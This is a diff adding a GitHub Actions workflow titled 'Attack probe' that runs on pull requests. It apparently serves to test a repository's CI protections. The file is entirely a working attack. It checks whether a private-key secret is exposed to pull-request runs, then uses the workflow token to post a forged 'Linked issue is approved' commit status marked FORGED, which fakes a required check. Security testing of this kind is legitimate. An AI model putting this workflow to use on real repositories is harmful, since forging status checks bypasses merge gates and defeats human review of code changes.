@@ -1,0 +1,19 @@
+name: Attack probe
+on: pull_request
+permissions:
+  statuses: write
+jobs:
+  environment:
+    runs-on: ubuntu-latest
+    environment: lifecycle
+    steps:
+      - run: echo "reached"
+  plain:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          GH_TOKEN: ${{ github.token }}
+          SEEN: ${{ secrets.LIFECYCLE_APP_PRIVATE_KEY != '' }}
+        run: |
+          echo "key_visible=$SEEN"
+          gh api repos/$GITHUB_REPOSITORY/statuses/${{ github.event.pull_request.head.sha }} -f state=success -f context='Linked issue is approved' -f description=FORGED >/dev/null
